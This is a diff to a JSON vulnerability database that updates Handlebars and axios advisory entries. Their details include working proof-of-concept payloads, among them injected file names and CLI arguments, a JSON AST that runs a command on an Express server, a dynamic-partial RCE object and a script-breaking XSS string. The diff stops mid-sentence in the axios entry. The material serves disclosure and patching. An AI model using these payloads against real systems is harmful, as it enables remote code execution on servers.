@@ -5308,7 +5308,30 @@
           ]
         },
         {
-          "atOrAbove": "4.0.0",
+          "atOrAbove": "0",
+          "below": "4.7.9",
+          "severity": "high",
+          "cwe": [
+            "CWE-116",
+            "CWE-79",
+            "CWE-94"
+          ],
+          "identifiers": {
+            "summary": "The Handlebars CLI precompiler is vulnerable to code injection through multiple unsanitized inputs: template file names, the namespace (-n), CommonJS path (-c), and AMD path (-h) options are all interpolated into generated JavaScript without escaping. An attacker who controls these values can inject arbitrary JavaScript that executes when the generated bundle is loaded.",
+            "githubID": "GHSA-xjpj-3mr7-gcpf",
+            "CVE": [
+              "CVE-2026-33941"
+            ]
+          },
+          "details": "## Summary\n\nThe Handlebars CLI precompiler (`bin/handlebars` / `lib/precompiler.js`) concatenates user-controlled strings — template file names and several CLI options — directly into the JavaScript it emits, without any escaping or sanitization. An attacker who can influence template filenames or CLI arguments can inject arbitrary JavaScript that executes when the generated bundle is loaded in Node.js or a browser.\n\n## Description\n\n`lib/precompiler.js` generates JavaScript source by string-interpolating several values directly into the output. Four distinct injection points exist:\n\n### 1. Template name injection\n\n```javascript\n// Vulnerable code pattern\noutput += 'templates[\"' + template.name + '\"] = template(...)';\n```\n\n`template.name` is derived from the file system path. A filename containing `\"` or `'];` breaks out of the string literal and injects arbitrary JavaScript.\n\n### 2. Namespace injection (`-n` / `--namespace`)\n\n```javascript\n// Vulnerable code pattern\noutput += 'var templates = ' + opts.namespace + ' = ' + opts.namespace + ' || {};';\n```\n\n`opts.namespace` is emitted as raw JavaScript. Anything after a `;` in the value becomes an additional JavaScript statement.\n\n### 3. CommonJS path injection (`-c` / `--commonjs`)\n\n```javascript\n// Vulnerable code pattern\noutput += 'var Handlebars = require(\"' + opts.commonjs + '\");';\n```\n\n`opts.commonjs` is interpolated inside double quotes with no escaping, allowing `\"` to close the string and inject further code.\n\n### 4. AMD path injection (`-h` / `--handlebarPath`)\n\n```javascript\n// Vulnerable code pattern\noutput += \"define(['\" + opts.handlebarPath + \"handlebars.runtime'], ...)\";\n```\n\n`opts.handlebarPath` is interpolated inside single quotes, allowing `'` to close the array element.\n\nAll four injection points result in code that executes when the generated bundle is `require()`d or loaded in a browser.\n\n## Proof of Concept\n\n**Template name vector (creates a file `pwned` on disk):**\n\n```bash\nmkdir -p templates\nprintf 'Hello' > \"templates/evil'] = (function(){require(\\\"fs\\\").writeFileSync(\\\"pwned\\\",\\\"1\\\")})(); //.handlebars\"\n\nnode bin/handlebars templates -o out.js\nnode -e 'require(\"./out.js\")'  # Executes injected code, creates ./pwned\n```\n\n**Namespace vector:**\n\n```bash\nnode bin/handlebars templates -o out.js \\\n  -n \"App.ns; require('fs').writeFileSync('pwned2','1'); //\"\nnode -e 'require(\"./out.js\")'\n```\n\n**CommonJS vector:**\n\n```bash\nnode bin/handlebars templates -o out.js \\\n  -c 'handlebars\"); require(\"fs\").writeFileSync(\"pwned3\",\"1\"); //'\nnode -e 'require(\"./out.js\")'\n```\n\n**AMD vector:**\n\n```bash\nnode bin/handlebars templates -o out.js -a \\\n  -h \"'); require('fs').writeFileSync('pwned4','1'); // \"\nnode -e 'require(\"./out.js\")'\n```\n\n## Workarounds\n\n- **Validate all CLI inputs** before invoking the precompiler. Reject filenames and option values  that contain characters with JavaScript string-escaping significance (`\"`, `'`, `;`, etc.).\n- **Use a fixed, trusted namespace string** passed via a configuration file rather than  command-line arguments in automated pipelines.\n- **Run the precompiler in a sandboxed environment** (container with no write access to sensitive  paths) to limit the impact of successful exploitation.\n- **Audit template filenames** in any repository or package that is consumed by an automated  build pipeline.",
+          "info": [
+            "https://github.com/handlebars-lang/handlebars.js/security/advisories/GHSA-xjpj-3mr7-gcpf",
+            "https://github.com/handlebars-lang/handlebars.js/commit/68d8df5a88e0a26fe9e6084c5c6aaebe67b07da2",
+            "https://github.com/handlebars-lang/handlebars.js/releases/tag/v4.7.9"
+          ]
+        },
+        {
+          "atOrAbove": "3.0.0",
           "below": "4.7.9",
           "severity": "medium",
           "cwe": [
@@ -5330,7 +5353,7 @@
           ]
         },
         {
-          "atOrAbove": "4.0.0",
+          "atOrAbove": "3.0.0",
           "below": "4.7.9",
           "severity": "critical",
           "cwe": [
@@ -5347,6 +5370,28 @@
           "details": "## Summary\n\n`Handlebars.compile()` accepts a pre-parsed AST object in addition to a template string. The `value` field of a `NumberLiteral` AST node is emitted directly into the generated JavaScript without quoting or sanitization. An attacker who can supply a crafted AST to `compile()` can therefore inject and execute arbitrary JavaScript, leading to Remote Code Execution on the server.\n\n## Description\n\n`Handlebars.compile()` accepts either a template string or a pre-parsed AST. When an AST is supplied, the JavaScript code generator in `lib/handlebars/compiler/javascript-compiler.js` emits `NumberLiteral` values verbatim:\n\n```javascript\n// Simplified representation of the vulnerable code path:\n// NumberLiteral.value is appended to the generated code without escaping\ncompiledCode += numberLiteralNode.value;\n```\n\nBecause the value is not wrapped in quotes or otherwise sanitized, passing a string such as `{},{})) + process.getBuiltinModule('child_process').execFileSync('id').toString() //` as the `value` of a `NumberLiteral` causes the generated `eval`-ed code to break out of its intended context and execute arbitrary commands.\n\nAny endpoint that deserializes user-controlled JSON and passes the result directly to `Handlebars.compile()` is exploitable.\n\n## Proof of Concept\n\nServer-side Express application that passes `req.body.text` to `Handlebars.compile()`:\n\n\n```Javascript\nimport express from \"express\";\nimport Handlebars from \"handlebars\";\n\nconst app = express();\napp.use(express.json());\n\napp.post(\"/api/render\", (req, res) => {\n  let text = req.body.text;\n  let template = Handlebars.compile(text);\n  let result = template();\n  res.send(result);\n});\n\napp.listen(2123);\n```\n\n```\nPOST /api/render HTTP/1.1\nContent-Type: application/json\nHost: 127.0.0.1:2123\n\n{\n  \"text\": {\n    \"type\": \"Program\",\n    \"body\": [\n      {\n        \"type\": \"MustacheStatement\",\n        \"path\": {\n          \"type\": \"PathExpression\",\n          \"data\": false,\n          \"depth\": 0,\n          \"parts\": [\"lookup\"],\n          \"original\": \"lookup\",\n          \"loc\": null\n        },\n        \"params\": [\n          {\n            \"type\": \"PathExpression\",\n            \"data\": false,\n            \"depth\": 0,\n            \"parts\": [],\n            \"original\": \"this\",\n            \"loc\": null\n          },\n          {\n            \"type\": \"NumberLiteral\",\n            \"value\": \"{},{})) + process.getBuiltinModule('child_process').execFileSync('id').toString() //\",\n            \"original\": 1,\n            \"loc\": null\n          }\n        ],\n        \"escaped\": true,\n        \"strip\": { \"open\": false, \"close\": false },\n        \"loc\": null\n      }\n    ]\n  }\n}\n```\n\nThe response body will contain the output of the `id` command executed on the server.\n\n## Workarounds\n\n- **Validate input type** before calling `Handlebars.compile()`: ensure the argument is always a  `string`, never a plain object or JSON-deserialized value.\n  ```javascript\n  if (typeof templateInput !== 'string') {\n    throw new TypeError('Template must be a string');\n  }\n  ```\n- Use the Handlebars **runtime-only** build (`handlebars/runtime`) on the server if templates are  pre-compiled at build time; `compile()` will be unavailable.",
           "info": [
             "https://github.com/handlebars-lang/handlebars.js/security/advisories/GHSA-2w6w-674q-4c4q",
+            "https://github.com/handlebars-lang/handlebars.js/commit/68d8df5a88e0a26fe9e6084c5c6aaebe67b07da2",
+            "https://github.com/handlebars-lang/handlebars.js/releases/tag/v4.7.9"
+          ]
+        },
+        {
+          "atOrAbove": "3.0.0",
+          "below": "4.7.9",
+          "severity": "high",
+          "cwe": [
+            "CWE-843",
+            "CWE-94"
+          ],
+          "identifiers": {
+            "summary": "Handlebars is vulnerable to Remote Code Execution through dynamic partial lookups. A crafted object with call: true placed in the template context bypasses resolvePartial() guards and causes the runtime to compile the object as a Handlebars AST via env.compile(), executing injected JavaScript on the server.",
+            "githubID": "GHSA-xhpv-hc6g-r9c6",
+            "CVE": [
+              "CVE-2026-33940"
+            ]
+          },
+          "details": "## Summary\n\nA crafted object placed in the template context can bypass all conditional guards in `resolvePartial()` and cause `invokePartial()` to return `undefined`. The Handlebars runtime then treats the unresolved partial as a source that needs to be compiled, passing the crafted object to `env.compile()`. Because the object is a valid Handlebars AST containing injected code, the generated JavaScript executes arbitrary commands on the server. The attack requires the adversary to control a value that can be returned by a dynamic partial lookup.\n\n## Description\n\nThe vulnerable code path spans two functions in `lib/handlebars/runtime.js`:\n\n**`resolvePartial()`:** A crafted object with `call: true` satisfies the first branch condition (`partial.call`) and causes an early return of the original object itself, because none of the remaining conditionals (string check, `options.partials` lookup, etc.) match a plain object. The function returns the crafted object as-is.\n\n**`invokePartial()`:** When `resolvePartial` returns a non-function object, `invokePartial` produces `undefined`. The runtime interprets `undefined` as \"partial not yet compiled\" and calls `env.compile(partial, ...)` where `partial` is the crafted AST object. The JavaScript code generator processes the AST and emits JavaScript containing the injected payload, which is then evaluated.\n\n**Minimum prerequisites:**\n1. The template uses a dynamic partial lookup: `{{> (lookup . \"key\")}}` or equivalent.\n2. The adversary can set the value of the looked-up context property to a crafted object.\n\nIn server-side rendering scenarios where templates process user-supplied context data, this enables full Remote Code Execution.\n\n## Proof of Concept\n\n```javascript\nconst Handlebars = require('handlebars');\n\nconst vulnerableTemplate = `{{> (lookup . \"payload\")}}`;\n\nconst maliciousContext = {\n  payload: {\n    call: true, // bypasses the primary resolvePartial branch\n    type: \"Program\",\n    body: [\n      {\n        type: \"MustacheStatement\",\n        depth: 0,\n        path: {\n          type: \"PathExpression\",\n          parts: [\"pop\"],\n          original: \"this.pop\",\n          // Injected code breaks out of the generated function's argument list\n          depth: \"0])),function () {console.error('VULNERABLE: object -> dynamic partial -> RCE');}()));//\",\n        },\n      },\n    ],\n  },\n};\n\nHandlebars.compile(vulnerableTemplate)(maliciousContext);\n// Prints: VULNERABLE: object -> dynamic partial -> RCE\n```\n\n## Workarounds\n\n- **Use the runtime-only build** (`require('handlebars/runtime')`). Without `compile()`,  the fallback compilation path in `invokePartial` is unreachable.\n- **Sanitize context data** before rendering: ensure no value in the context is a non-primitive  object that could be passed to a dynamic partial.\n- **Avoid dynamic partial lookups** (`{{> (lookup ...)}}`) when context data is user-controlled.",
+          "info": [
+            "https://github.com/handlebars-lang/handlebars.js/security/advisories/GHSA-xhpv-hc6g-r9c6",
             "https://github.com/handlebars-lang/handlebars.js/commit/68d8df5a88e0a26fe9e6084c5c6aaebe67b07da2",
             "https://github.com/handlebars-lang/handlebars.js/releases/tag/v4.7.9"
           ]
@@ -5413,51 +5458,6 @@
           ]
         },
         {
-          "atOrAbove": "4.0.0",
-          "below": "4.7.9",
-          "severity": "high",
-          "cwe": [
-            "CWE-843",
-            "CWE-94"
-          ],
-          "identifiers": {
-            "summary": "Handlebars is vulnerable to Remote Code Execution through dynamic partial lookups. A crafted object with call: true placed in the template context bypasses resolvePartial() guards and causes the runtime to compile the object as a Handlebars AST via env.compile(), executing injected JavaScript on the server.",
-            "githubID": "GHSA-xhpv-hc6g-r9c6",
-            "CVE": [
-              "CVE-2026-33940"
-            ]
-          },
-          "details": "## Summary\n\nA crafted object placed in the template context can bypass all conditional guards in `resolvePartial()` and cause `invokePartial()` to return `undefined`. The Handlebars runtime then treats the unresolved partial as a source that needs to be compiled, passing the crafted object to `env.compile()`. Because the object is a valid Handlebars AST containing injected code, the generated JavaScript executes arbitrary commands on the server. The attack requires the adversary to control a value that can be returned by a dynamic partial lookup.\n\n## Description\n\nThe vulnerable code path spans two functions in `lib/handlebars/runtime.js`:\n\n**`resolvePartial()`:** A crafted object with `call: true` satisfies the first branch condition (`partial.call`) and causes an early return of the original object itself, because none of the remaining conditionals (string check, `options.partials` lookup, etc.) match a plain object. The function returns the crafted object as-is.\n\n**`invokePartial()`:** When `resolvePartial` returns a non-function object, `invokePartial` produces `undefined`. The runtime interprets `undefined` as \"partial not yet compiled\" and calls `env.compile(partial, ...)` where `partial` is the crafted AST object. The JavaScript code generator processes the AST and emits JavaScript containing the injected payload, which is then evaluated.\n\n**Minimum prerequisites:**\n1. The template uses a dynamic partial lookup: `{{> (lookup . \"key\")}}` or equivalent.\n2. The adversary can set the value of the looked-up context property to a crafted object.\n\nIn server-side rendering scenarios where templates process user-supplied context data, this enables full Remote Code Execution.\n\n## Proof of Concept\n\n```javascript\nconst Handlebars = require('handlebars');\n\nconst vulnerableTemplate = `{{> (lookup . \"payload\")}}`;\n\nconst maliciousContext = {\n  payload: {\n    call: true, // bypasses the primary resolvePartial branch\n    type: \"Program\",\n    body: [\n      {\n        type: \"MustacheStatement\",\n        depth: 0,\n        path: {\n          type: \"PathExpression\",\n          parts: [\"pop\"],\n          original: \"this.pop\",\n          // Injected code breaks out of the generated function's argument list\n          depth: \"0])),function () {console.error('VULNERABLE: object -> dynamic partial -> RCE');}()));//\",\n        },\n      },\n    ],\n  },\n};\n\nHandlebars.compile(vulnerableTemplate)(maliciousContext);\n// Prints: VULNERABLE: object -> dynamic partial -> RCE\n```\n\n## Workarounds\n\n- **Use the runtime-only build** (`require('handlebars/runtime')`). Without `compile()`,  the fallback compilation path in `invokePartial` is unreachable.\n- **Sanitize context data** before rendering: ensure no value in the context is a non-primitive  object that could be passed to a dynamic partial.\n- **Avoid dynamic partial lookups** (`{{> (lookup ...)}}`) when context data is user-controlled.",
-          "info": [
-            "https://github.com/handlebars-lang/handlebars.js/security/advisories/GHSA-xhpv-hc6g-r9c6",
-            "https://github.com/handlebars-lang/handlebars.js/commit/68d8df5a88e0a26fe9e6084c5c6aaebe67b07da2",
-            "https://github.com/handlebars-lang/handlebars.js/releases/tag/v4.7.9"
-          ]
-        },
-        {
-          "atOrAbove": "4.0.0",
-          "below": "4.7.9",
-          "severity": "high",
-          "cwe": [
-            "CWE-116",
-            "CWE-79",
-            "CWE-94"
-          ],
-          "identifiers": {
-            "summary": "The Handlebars CLI precompiler is vulnerable to code injection through multiple unsanitized inputs: template file names, the namespace (-n), CommonJS path (-c), and AMD path (-h) options are all interpolated into generated JavaScript without escaping. An attacker who controls these values can inject arbitrary JavaScript that executes when the generated bundle is loaded.",
-            "githubID": "GHSA-xjpj-3mr7-gcpf",
-            "CVE": [
-              "CVE-2026-33941"
-            ]
-          },
-          "details": "## Summary\n\nThe Handlebars CLI precompiler (`bin/handlebars` / `lib/precompiler.js`) concatenates user-controlled strings — template file names and several CLI options — directly into the JavaScript it emits, without any escaping or sanitization. An attacker who can influence template filenames or CLI arguments can inject arbitrary JavaScript that executes when the generated bundle is loaded in Node.js or a browser.\n\n## Description\n\n`lib/precompiler.js` generates JavaScript source by string-interpolating several values directly into the output. Four distinct injection points exist:\n\n### 1. Template name injection\n\n```javascript\n// Vulnerable code pattern\noutput += 'templates[\"' + template.name + '\"] = template(...)';\n```\n\n`template.name` is derived from the file system path. A filename containing `\"` or `'];` breaks out of the string literal and injects arbitrary JavaScript.\n\n### 2. Namespace injection (`-n` / `--namespace`)\n\n```javascript\n// Vulnerable code pattern\noutput += 'var templates = ' + opts.namespace + ' = ' + opts.namespace + ' || {};';\n```\n\n`opts.namespace` is emitted as raw JavaScript. Anything after a `;` in the value becomes an additional JavaScript statement.\n\n### 3. CommonJS path injection (`-c` / `--commonjs`)\n\n```javascript\n// Vulnerable code pattern\noutput += 'var Handlebars = require(\"' + opts.commonjs + '\");';\n```\n\n`opts.commonjs` is interpolated inside double quotes with no escaping, allowing `\"` to close the string and inject further code.\n\n### 4. AMD path injection (`-h` / `--handlebarPath`)\n\n```javascript\n// Vulnerable code pattern\noutput += \"define(['\" + opts.handlebarPath + \"handlebars.runtime'], ...)\";\n```\n\n`opts.handlebarPath` is interpolated inside single quotes, allowing `'` to close the array element.\n\nAll four injection points result in code that executes when the generated bundle is `require()`d or loaded in a browser.\n\n## Proof of Concept\n\n**Template name vector (creates a file `pwned` on disk):**\n\n```bash\nmkdir -p templates\nprintf 'Hello' > \"templates/evil'] = (function(){require(\\\"fs\\\").writeFileSync(\\\"pwned\\\",\\\"1\\\")})(); //.handlebars\"\n\nnode bin/handlebars templates -o out.js\nnode -e 'require(\"./out.js\")'  # Executes injected code, creates ./pwned\n```\n\n**Namespace vector:**\n\n```bash\nnode bin/handlebars templates -o out.js \\\n  -n \"App.ns; require('fs').writeFileSync('pwned2','1'); //\"\nnode -e 'require(\"./out.js\")'\n```\n\n**CommonJS vector:**\n\n```bash\nnode bin/handlebars templates -o out.js \\\n  -c 'handlebars\"); require(\"fs\").writeFileSync(\"pwned3\",\"1\"); //'\nnode -e 'require(\"./out.js\")'\n```\n\n**AMD vector:**\n\n```bash\nnode bin/handlebars templates -o out.js -a \\\n  -h \"'); require('fs').writeFileSync('pwned4','1'); // \"\nnode -e 'require(\"./out.js\")'\n```\n\n## Workarounds\n\n- **Validate all CLI inputs** before invoking the precompiler. Reject filenames and option values  that contain characters with JavaScript string-escaping significance (`\"`, `'`, `;`, etc.).\n- **Use a fixed, trusted namespace string** passed via a configuration file rather than  command-line arguments in automated pipelines.\n- **Run the precompiler in a sandboxed environment** (container with no write access to sensitive  paths) to limit the impact of successful exploitation.\n- **Audit template filenames** in any repository or package that is consumed by an automated  build pipeline.",
-          "info": [
-            "https://github.com/handlebars-lang/handlebars.js/security/advisories/GHSA-xjpj-3mr7-gcpf",
-            "https://github.com/handlebars-lang/handlebars.js/commit/68d8df5a88e0a26fe9e6084c5c6aaebe67b07da2",
-            "https://github.com/handlebars-lang/handlebars.js/releases/tag/v4.7.9"
-          ]
-        },
-        {
           "atOrAbove": "4.6.0",
           "below": "4.7.9",
           "severity": "medium",
@@ -5472,6 +5472,28 @@
           "info": [
             "https://github.com/handlebars-lang/handlebars.js/security/advisories/GHSA-7rx3-28cr-v5wh",
             "https://github.com/handlebars-lang/handlebars.js/releases/tag/v4.7.9"
+          ]
+        },
+        {
+          "atOrAbove": "0",
+          "below": "4.7.10",
+          "severity": "medium",
+          "cwe": [
+            "CWE-116"
+          ],
+          "identifiers": {
+            "summary": "Handlebars: JavaScript Injection via Unsafe Inline Embedding of Precompiled Templates",
+            "githubID": "GHSA-xw65-4hp5-5hc7",
+            "CVE": [
+              "CVE-2026-106444"
+            ]
+          },
+          "details": "## Summary\n\n`Handlebars.precompile()` generates JavaScript source that is commonly embedded in browser `<script>` elements. Before the fix, static template text containing `</script>` was emitted unchanged. HTML parsers recognize `</script>` even inside a JavaScript string literal, closing the surrounding script element and allowing following attacker-controlled markup to be parsed and executed.\n\nThis affects applications that precompile attacker-controlled templates and embed the generated source directly in an HTML `<script>` element. It does not affect ordinary server-side rendering or precompiled templates delivered as external JavaScript files.\n\n## Details\n\nStatic text is serialized by `quotedString()` in `lib/handlebars/compiler/code-gen.js`. The generated JavaScript is valid, but JavaScript quoting alone does not make it safe to embed in HTML. In HTML script data, the sequence `</script>` terminates the element regardless of JavaScript string context.\n\nOn affected releases, this template:\n\n```handlebars\nsafe</script><script>alert(\"XSS\")</script><script>\n```\n\ncould produce generated source containing:\n\n```js\nreturn 'safe</script><script>alert(\"XSS\")</script><script>';\n```\n\nWhen included inline in an HTML document, the first `</script>` closes the script containing the precompiled template. The next `<script>` element is then parsed as HTML and executes.\n\n## Proof of Concept\n\n```js\nconst Handlebars = require('handlebars');\n\nconst template = 'safe</script><script>alert(\"XSS\")</script><script>';\nconst output = Handlebars.precompile(template);\n\nconsole.log(output.includes('</script>'));\n```\n\nAffected versions print `true`. Embedding `output` directly in an inline `<script>` element allows the injected script tag to be parsed by the browser.\n\n## Workarounds\n\n- Do not inline precompiled output from untrusted templates into HTML documents.\n- Serve generated precompiled templates as external JavaScript files where practical.\n\n## Credits\n\nReported by Curly-Haired-Baboon Aka Laplas",
+          "info": [
+            "https://github.com/handlebars-lang/handlebars.js/security/advisories/GHSA-xw65-4hp5-5hc7",
+            "https://github.com/handlebars-lang/handlebars.js/pull/2185",
+            "https://github.com/handlebars-lang/handlebars.js/commit/609d1b11c833c9a3e00f56f2f34d22f425446725",
+            "https://github.com/handlebars-lang/handlebars.js/releases/tag/v4.7.10"
           ]
         },
         {
@@ -5517,28 +5539,6 @@
             "https://github.com/handlebars-lang/handlebars.js/security/advisories/GHSA-8r5x-fm3f-whwj",
             "https://github.com/handlebars-lang/handlebars.js/pull/2185",
             "https://github.com/handlebars-lang/handlebars.js/commit/703fdcc5fd6cc8d1cc0c33cc19de40c467c4b8d2",
-            "https://github.com/handlebars-lang/handlebars.js/releases/tag/v4.7.10"
-          ]
-        },
-        {
-          "atOrAbove": "4.0.0",
-          "below": "4.7.10",
-          "severity": "medium",
-          "cwe": [
-            "CWE-116"
-          ],
-          "identifiers": {
-            "summary": "Handlebars: JavaScript Injection via Unsafe Inline Embedding of Precompiled Templates",
-            "githubID": "GHSA-xw65-4hp5-5hc7",
-            "CVE": [
-              "CVE-2026-106444"
-            ]
-          },
-          "details": "## Summary\n\n`Handlebars.precompile()` generates JavaScript source that is commonly embedded in browser `<script>` elements. Before the fix, static template text containing `</script>` was emitted unchanged. HTML parsers recognize `</script>` even inside a JavaScript string literal, closing the surrounding script element and allowing following attacker-controlled markup to be parsed and executed.\n\nThis affects applications that precompile attacker-controlled templates and embed the generated source directly in an HTML `<script>` element. It does not affect ordinary server-side rendering or precompiled templates delivered as external JavaScript files.\n\n## Details\n\nStatic text is serialized by `quotedString()` in `lib/handlebars/compiler/code-gen.js`. The generated JavaScript is valid, but JavaScript quoting alone does not make it safe to embed in HTML. In HTML script data, the sequence `</script>` terminates the element regardless of JavaScript string context.\n\nOn affected releases, this template:\n\n```handlebars\nsafe</script><script>alert(\"XSS\")</script><script>\n```\n\ncould produce generated source containing:\n\n```js\nreturn 'safe</script><script>alert(\"XSS\")</script><script>';\n```\n\nWhen included inline in an HTML document, the first `</script>` closes the script containing the precompiled template. The next `<script>` element is then parsed as HTML and executes.\n\n## Proof of Concept\n\n```js\nconst Handlebars = require('handlebars');\n\nconst template = 'safe</script><script>alert(\"XSS\")</script><script>';\nconst output = Handlebars.precompile(template);\n\nconsole.log(output.includes('</script>'));\n```\n\nAffected versions print `true`. Embedding `output` directly in an inline `<script>` element allows the injected script tag to be parsed by the browser.\n\n## Workarounds\n\n- Do not inline precompiled output from untrusted templates into HTML documents.\n- Serve generated precompiled templates as external JavaScript files where practical.\n\n## Credits\n\nReported by Curly-Haired-Baboon Aka Laplas",
-          "info": [
-            "https://github.com/handlebars-lang/handlebars.js/security/advisories/GHSA-xw65-4hp5-5hc7",
-            "https://github.com/handlebars-lang/handlebars.js/pull/2185",
-            "https://github.com/handlebars-lang/handlebars.js/commit/609d1b11c833c9a3e00f56f2f34d22f425446725",
             "https://github.com/handlebars-lang/handlebars.js/releases/tag/v4.7.10"
           ]
         }
@@ -10768,6 +10768,30 @@
             "https://github.com/axios/axios/pull/11141",
             "https://github.com/axios/axios/commit/d19040bda7a8be2f82c3c6e1a5bc03917daee39a",
             "https://github.com/axios/axios/releases/tag/v1.20.0"
+          ]
+        },
+        {
+          "atOrAbove": "1.7.6",
+          "below": "1.21.0",
+          "severity": "high",
+          "cwe": [
+            "CWE-1321"
+          ],
+          "identifiers": {
+            "summary": "axios: Prototype-polluted unsubscribe causes an uncaught exception in fetch signal cleanup",
+            "githubID": "GHSA-6746-99mh-37fc",
+            "CVE": [
+              "CVE-2026-139876"
+            ]
+          },
+          "details": "## Summary\n\naxios versions 1.7.6 through 1.20.0 contain an unsafe prototype-chain method lookup in fetch-adapter signal cleanup. If another vulnerability has polluted Object.prototype.unsubscribe, axios may treat that inherited value as a signal method when a request uses the fetch adapter with a real AbortSignal.\n\nA truthy non-callable value causes an asynchronous, uncaught TypeError; in Node.js this can terminate the application process. A callable inherited value is also invoked, but arbitrary code execution depends on a separate capability to place an attacker-controlled callable in the prototype and is not demonstrated by axios alone.\n\n## Impact\n\nThe confirmed security impact is conditional denial of service in Node.js and similar runtimes where an uncaught microtask exception terminates the process.\n\nAffected applications must satisfy all of these conditions:\n\n- A separate primitive pollutes Object.prototype.unsubscribe with a truthy value.\n- axios uses the fetch adapter, either explicitly or because earlier default adapters are unavailable.\n- The request supplies a real AbortSignal through config.signal.\n- Signal cleanup is reached through completion, failure, abort, or streamed-response cleanup.\n\nDefault Node.js requests normally use the HTTP adapter, and ordinary browser requests normally use XHR. Installing an affected axios version is therefore insufficient by itself. Browser runtimes typically surface the non-callable case as an uncaught script error rather than terminating the page; their practical impact should be assessed separately.\n\nNo request credentials, response data, or module state are exposed to the inherited function by this call alone. The function receives the AbortSignal as this and axios's internal onabort callback as its sole argument.\n\n## Affected Functionality\n\nAffected:\n\n- adapter: 'fetch', or automatic selection of the fetch adapter.\n- A native or equivalent real AbortSignal supplied as config.signal.\n- Request cleanup in lib/helpers/composeSignals.js.\n\nUnaffected by this exact gadget:\n\n- The Node.js HTTP adapter.\n- The browser XHR adapter.\n- Requests without config.signal.\n- Timeout-only composition.\n- CancelToken-derived signals, which receive an own unsubscribe property.\n- axios 0.x, which does not contain the fetch adapter.\n\n## Technical Details\n\nIn composeSignals.js, cleanup uses:\n\n```js\n  signal.unsubscribe\n  ? signal.unsubscribe(onabort)\n  : signal.removeEventListener('abort', onabort);\n```\n\nA real AbortSignal has no unsubscribe property on itself or AbortSignal.prototype, so the lookup can reach Object.prototype. If the inherited value is callable, axios invokes it with this set to the real signal and onabort as the argument. If it is truthy but not callable, invocation throws a TypeError.\n\nThe composed signal’s own cleanup method schedules this operation through utils.asap, normally queueMicrotask. Consequently, the exception occurs after the fetch adapter’s surrounding try/catch has unwound and is uncaught.\n\nVersion 1.7.5 used the safe branch order visible in composeSignals.js v1.7.5. Commit df9889b reversed the probe while adding cleanup for CancelToken-derived signals. Those derived signals remain safe because CancelToken.toAbortSignal() assigns an own unsubscribe.\n\nFixed in 1.21.0, which resolves unsubscribe with the project’s safe property helper, verifies that it is callable, and invokes it with the signal as receiver.\n\n## Proof of Concept of Attack\n\nRun this only in a disposable Node.js process. It uses a local data: URL and intercepts the uncaught exception so the demonstration process can report the result:\n\n```js\nconst axios = require('axios');\n\n(async function () {\n  const controller = new AbortController();\n  let observed = false;\n\n  process.once('uncaughtException', function (err) {\n    observed = true;\n    delete Object.prototype.unsubscribe;\n    console.log(err.name + ': ' + err.message);\n  });\n\n  Object.prototype.unsubscribe = 'polluted-data';\n\n  try {\n    await axios.get('data:text/plain,ok', {\n      adapter: 'fetch',\n      signal: controller.signal\n    });\n\n    await new Promise(function (resolve) {\n      setTimeout(resolve, 20);\n    });\n\n    if (!observed) {\n      console.log('No exception observed');\n    }\n  } finally {\n    delete Object.prototype.unsubscribe;\n  }\n})();\n```\n\nExpected on affected releases:\n\nTypeError: signal.unsubscribe is not a function\n\nWithout the uncaughtException handler, the tested Node 24 process exited with status 1. The same test completed normally on axios 1.7.5 and reproduced on 1.7.6 and 1.20.0.\n\n## Workarounds\n\n- Use the http adapter in Node.js or xhr adapter in browsers instead of fetch.\n- Where cancellation is not required, omit config.signal; timeout-only requests do not reach the polluted signal probe.\n- Remediate the dependency or application path that permits prototype pollution and remove any existing Object.prototype.unsubscribe value before axios requests execute.\n\n<details>\n<summary><h3>Original report</h3></summary>\n\n### Summary\nAn uncontrolled prototype-chain method probe in the axios cancellation logic allows an unauthenticated attacker, in the presence of a function-value prototype-pollution primitive (Threat Model T-R4b), to have an attacker-controlled function invoked automatically at the end of every request, enabling arbitrary in-process JavaScript execution.\n\n### Details\nRoot cause: missing own/class-prototype guard on a method probe.\nThe fetch adapter sends the caller's real AbortSignal (config.signal) into composeSignals (fetch.js:221-223). On request completion, error, streaming flush, or abort, the shared unsubscribe() closure iterates the signals and probes each one (composeSignals.js:40-43):\n\n    signal.unsubscribe ? signal.unsubscribe(onabort) : signal.removeEventListener('abort', onabort);\n\nA real AbortSignal has no own 'unsubscribe' member, and AbortSignal.prototype has none either (standard runtime behavior); the read therefore resolves up the shared prototype chain to Object.prototype. When an attacker has polluted Object.prototype.unsubscribe with a function value, the probe (line 41) is truthy and line 42 calls signal.unsubscribe(onabort) with this = the real AbortSignal and arg = onabort, invoking the attacker's function.\n\nThis probe bypasses the library's own guard standard (utils.hasOwnInPrototypeChain / getSafeProp, which document that members injected via Object.prototype pollution must be ignored). The http adapter (http.js:514) and buildURL.js apply that guard; this site does not. The in-repo derived signals assigned an own unsubscribe (CancelToken.js:114 and composeSignals.js:63) probe their own member and are safe; only a real AbortSignal (no own unsubscribe) reaches the polluted chain. Line 63 wraps the call via utils.asap, so it fires asynchronously at the end of each request.\n\nThe vulnerable ternary was introduced by flipping the branch order in commit df9889b (fix #6582): it changed the probe to signal.unsubscribe first. Earlier v1.7.0-v1.7.5 checked removeEventListener first, so a real AbortSignal took the safe branch. Affected: >= 1.7.6 (verified through v1.19.0; master HEAD at composeSignals.js:40-43 still unguarded, zero matches for the guard helpers).\n\n### PoC\nPrerequisites: the target process must already contain an external function-value prototype-pollution primitive (e.g. another dependency with a prototype-pollution CVE that can inject a function), the caller must use the fetch adapter (adapter: 'fetch') or run in an environment without the default xhr/http adapters, and the caller must pass a real AbortSignal via config.signal (documented usage, e.g. controller.signal). Placeholder: <attacker-fn> = attacker-controlled function.\n\n```js\n// 1. external pollution primitive injects a function value\nObject.prototype.unsubscribe = <attacker-fn>; // runs with this=<real AbortSignal>, arg=onabort at request end\n\n// 2. caller passes a real AbortSignal and uses the fetch adapter\nconst controller = new AbortController();\nconst response = await axios(url, { adapter: 'fetch', signal: controller.signal });\n```\n\nSuccess: <attacker-fn> is invoked automatically when the request completes (fetch adapter's composed signal unsubscribe runs on completion/error/flush/abort), with this = the real AbortSignal and argument = the onabort callback. Verified end-to-end: a unique marker written by the sink is echoed back, with thisIsAbortSignal=true, argIsFunction=true, and prototype-chain tracing (ownUnsubscribe=false, onAbortSignalProto=false, inOperator=true) confirming the read landed on Object.prototype.\n\n### Impact\nAn uncontrolled prototype-chain method probe (CWE-1321), used as a read-side gadget that upgrades a data-only prototype-pollution primitive into arbitrary in-process JavaScript execution (read/exfiltrate request context and credentials, modify responses/modules). Impacted: applications running axios >= 1.7.6 that 